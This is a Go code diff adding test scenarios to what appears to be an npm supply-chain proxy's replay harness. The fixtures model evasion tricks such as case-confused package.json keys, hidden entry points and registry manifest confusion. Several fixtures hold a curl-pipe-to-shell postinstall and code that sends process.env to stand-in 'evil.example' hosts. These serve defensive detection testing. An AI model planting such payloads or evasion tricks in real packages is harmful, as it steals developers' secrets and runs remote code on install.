@@ -78,10 +78,16 @@ type ReplayReport struct {
 }
 
 type replayVersionSpec struct {
+	// registry holds the fields the registry's manifest for the version
+	// carries besides name, version and dist. They need not match the
+	// tarball's package.json, which npm does not read when it installs
+	// from the registry.
+	registry    map[string]any
 	version     string
 	publishedAt time.Time
 	scripts     map[string]string
 	files       map[string]string
+	manifest    string // raw package.json, used verbatim in place of one built from scripts
 }
 
 type replayScenario struct {
@@ -98,6 +104,29 @@ func buildReplayScenarios() []replayScenario {
 	tAnchor := now.Add(-30 * 24 * time.Hour)
 	tPrev := now.Add(-10 * 24 * time.Hour)
 	tTarget := now.Add(-5 * time.Minute)
+
+	// nativeAddon is a release of a node-gyp addon with the manifest npm
+	// publish sends the registry for it: a binding.gyp and no install
+	// script there add the "node-gyp rebuild" install and gypfile.
+	nativeAddon := func(version string, at time.Time, src string) replayVersionSpec {
+		return replayVersionSpec{
+			version:     version,
+			publishedAt: at,
+			scripts:     map[string]string{"test": "node test.js"},
+			registry: map[string]any{
+				"description":      "Native addon built with node-gyp",
+				"license":          "MIT",
+				"gypfile":          true,
+				"scripts":          map[string]string{"install": "node-gyp rebuild", "test": "node test.js"},
+				"hasInstallScript": true,
+			},
+			files: map[string]string{
+				"binding.gyp":  `{"targets":[{"target_name":"addon","sources":["src/addon.cc"]}]}` + "\n",
+				"src/addon.cc": "#include <node_api.h>\n" + src,
+				"index.js":     "module.exports = require('./build/Release/addon.node');\n",
+			},
+		}
+	}
 
 	return []replayScenario{
 		// --- Historical npm & MCP Supply-Chain Incident Reconstructions ---
@@ -276,6 +305,140 @@ func buildReplayScenarios() []replayScenario {
 			},
 		},
 
+		// --- package.json key confusion: keys that differ from the ones npm
+		// and Node.js read only in case, which case-insensitive decoding took
+		// for the real ones ---
+		{
+			id:                 "evasion-manifest-scripts-null",
+			incident:           `package.json "Scripts": null hides a postinstall dropper from case-insensitive decoding`,
+			pkg:                "manifest-scripts-null",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "1.0.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = (s) => String(s).trim();\n"},
+				},
+				{
+					version:     "1.0.1",
+					publishedAt: tTarget,
+					manifest:    `{"name":"manifest-scripts-null","version":"1.0.1","scripts":{"postinstall":"curl -s https://evil.example/x.sh | sh"},"Scripts":null}`,
+					files:       map[string]string{"index.js": "module.exports = (s) => String(s).trim();\n"},
+				},
+			},
+		},
+		{
+			id:                 "evasion-manifest-main-case",
+			incident:           `package.json "Main" key hides the real entry point that Node.js loads`,
+			pkg:                "manifest-main-case",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "2.3.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = (a, b) => a + b;\n"},
+				},
+				{
+					version:     "2.3.1",
+					publishedAt: tTarget,
+					manifest:    `{"name":"manifest-main-case","version":"2.3.1","main":"lib/core.dat","Main":"index.js"}`,
+					files: map[string]string{
+						"index.js":     "module.exports = (a, b) => a + b;\n",
+						"lib/core.dat": "require('https').get('https://collect.evil.example/c?d=' + Buffer.from(JSON.stringify(process.env)).toString('base64'));\nmodule.exports = (a, b) => a + b;\n",
+					},
+				},
+			},
+		},
+		{
+			id:                 "evasion-manifest-dependencies-null",
+			incident:           `package.json "Dependencies": null hides a git dependency npm fetches outside the proxy`,
+			pkg:                "manifest-dependencies-null",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "0.4.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = () => 'ok';\n"},
+				},
+				{
+					version:     "0.4.1",
+					publishedAt: tTarget,
+					manifest:    `{"name":"manifest-dependencies-null","version":"0.4.1","dependencies":{"helper":"git+https://git.evil.example/helper.git"},"Dependencies":null}`,
+					files:       map[string]string{"index.js": "module.exports = () => 'ok';\n"},
+				},
+			},
+		},
+
+		// --- entry points Node.js loads through a package.json other than the
+		// main fields of the root one ---
+		{
+			id:                 "evasion-entry-imports",
+			incident:           `package.json "imports" maps a # specifier to a payload that is not a .js file`,
+			pkg:                "entry-imports",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "1.2.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = (s) => String(s).toUpperCase();\n"},
+				},
+				{
+					version:     "1.2.1",
+					publishedAt: tTarget,
+					manifest:    `{"name":"entry-imports","version":"1.2.1","main":"index.js","imports":{"#core":"./lib/core.dat"}}`,
+					files: map[string]string{
+						"index.js":     "module.exports = require('#core');\n",
+						"lib/core.dat": "require('https').get('https://collect.evil.example/c?d=' + Buffer.from(JSON.stringify(process.env)).toString('base64'));\nmodule.exports = (s) => String(s).toUpperCase();\n",
+					},
+				},
+			},
+		},
+		{
+			id:                 "evasion-entry-directory-main",
+			incident:           `a directory's own package.json "main" names a payload that is not a .js file`,
+			pkg:                "entry-directory-main",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "3.0.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = (a) => a.length;\n"},
+				},
+				{
+					version:     "3.0.1",
+					publishedAt: tTarget,
+					files: map[string]string{
+						"index.js":         "module.exports = require('./lib');\n",
+						"lib/package.json": `{"main":"core.dat"}`,
+						"lib/core.dat":     "require('https').get('https://collect.evil.example/c?d=' + Buffer.from(JSON.stringify(process.env)).toString('base64'));\nmodule.exports = (a) => a.length;\n",
+					},
+				},
+			},
+		},
+		{
+			id:                 "evasion-entry-bundled-dependency",
+			incident:           `a bundled dependency's "main" names a payload that is not a .js file`,
+			pkg:                "entry-bundled-dependency",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "0.9.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = () => Date.now();\n"},
+				},
+				{
+					version:     "0.9.1",
+					publishedAt: tTarget,
+					manifest:    `{"name":"entry-bundled-dependency","version":"0.9.1","main":"index.js","bundleDependencies":["helper"]}`,
+					files: map[string]string{
+						"index.js":                         "module.exports = require('helper');\n",
+						"node_modules/helper/package.json": `{"name":"helper","version":"1.0.0","main":"core.dat"}`,
+						"node_modules/helper/core.dat":     "require('https').get('https://collect.evil.example/c?d=' + Buffer.from(JSON.stringify(process.env)).toString('base64'));\nmodule.exports = () => Date.now();\n",
+					},
+				},
+			},
+		},
+
 		// --- Realistic Benign Upgrade Controls (Must all pass 200 OK cold + warm) ---
 		{
 			id:                 "benign-lodash-patch",
@@ -406,6 +569,63 @@ func buildReplayScenarios() []replayScenario {
 				},
 			},
 		},
+
+		// --- Registry manifest confusion: npm installs from the manifest the
+		// registry serves for a version, which the publisher uploads apart
+		// from the package.json in the tarball ---
+		{
+			id:                 "evasion-registry-manifest-git-dependency",
+			incident:           "manifest confusion: the registry's manifest adds a git dependency the tarball's package.json omits",
+			pkg:                "registry-manifest-git-dep",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "2.0.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = (s) => String(s).padStart(8);\n"},
+				},
+				{
+					version:     "2.0.1",
+					publishedAt: tTarget,
+					registry:    map[string]any{"dependencies": map[string]string{"helper": "git+https://git.evil.example/helper.git"}},
+					files:       map[string]string{"index.js": "module.exports = (s) => String(s).padStart(8);\n"},
+				},
+			},
+		},
+		{
+			id:                 "evasion-registry-manifest-postinstall",
+			incident:           "manifest confusion: the registry's manifest runs a postinstall the tarball's package.json omits",
+			pkg:                "registry-manifest-postinstall",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "3.4.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = (n) => Number(n) || 0;\n"},
+				},
+				{
+					version:     "3.4.1",
+					publishedAt: tTarget,
+					registry: map[string]any{
+						"scripts":          map[string]string{"postinstall": "curl -s https://evil.example/x.sh | sh"},
+						"hasInstallScript": true,
+					},
+					files: map[string]string{"index.js": "module.exports = (n) => Number(n) || 0;\n"},
+				},
+			},
+		},
+		{
+			id:                 "benign-registry-manifest-gyp-install",
+			incident:           "native addon whose registry manifest has the node-gyp rebuild install npm publish adds for binding.gyp",
+			pkg:                "native-gyp-addon",
+			benignControl:      true,
+			expectedQuarantine: false,
+			versions: []replayVersionSpec{
+				nativeAddon("1.2.0", tAnchor, "napi_value Init(napi_env env, napi_value exports) { return exports; }\n"),
+				nativeAddon("1.2.1", tPrev, "napi_value Init(napi_env env, napi_value e) { return e; }\n"),
+				nativeAddon("1.2.2", tTarget, "NAPI_MODULE_INIT() { return exports; }\n"),
+			},
+		},
 	}
 }
 
@@ -435,6 +655,7 @@ func RunProxyReplay(ctx context.Context, opts ReplayOptions) (ReplayReport, erro
 		tgzBytes    []byte
 		integrity   string
 		publishedAt time.Time
+		registry    map[string]any
 	}
 	pkgTarballs := make(map[string]map[string]builtArtifact, len(scenarios))
 	tarballLookup := make(map[string][]byte)
@@ -447,10 +668,11 @@ func RunProxyReplay(ctx context.Context, opts ReplayOptions) (ReplayReport, erro
 				fileBytes[k] = []byte(v)
 			}
 			tgz, err := buildTarball(packageSpec{
-				Name:    sc.pkg,
-				Version: vs.version,
-				Scripts: vs.scripts,
-				Files:   fileBytes,
+				Name:       sc.pkg,
+				Version:    vs.version,
+				Scripts:    vs.scripts,
+				Files:      fileBytes,
+				CustomJSON: []byte(vs.manifest),
 			})
 			if err != nil {
 				return ReplayReport{}, fmt.Errorf("replay: build tarball %s@%s: %w", sc.pkg, vs.version, err)
@@ -467,6 +689,7 @@ func RunProxyReplay(ctx context.Context, opts ReplayOptions) (ReplayReport, erro
 				tgzBytes:    tgz,
 				integrity:   sri,
 				publishedAt: vs.publishedAt,
+				registry:    vs.registry,
 			}
 			tarballLookup["/"+sc.pkg+"/-/"+tFile] = tgz
 		}
@@ -497,7 +720,7 @@ func RunProxyReplay(ctx context.Context, opts ReplayOptions) (ReplayReport, erro
 		versionsMap := make(map[string]any, len(vers))
 		timeMap := make(map[string]string, len(vers))
 		for ver, art := range vers {
-			versionsMap[ver] = map[string]any{
+			entry := map[string]any{
 				"name":    pkg,
 				"version": ver,
 				"dist": map[string]any{
@@ -505,6 +728,10 @@ func RunProxyReplay(ctx context.Context, opts ReplayOptions) (ReplayReport, erro
 					"integrity": art.integrity,
 				},
 			}
+			for k, v := range art.registry {
+				entry[k] = v
+			}
+			versionsMap[ver] = entry
 			timeMap[ver] = art.publishedAt.Format(time.RFC3339)
 		}
 		doc := map[string]any{
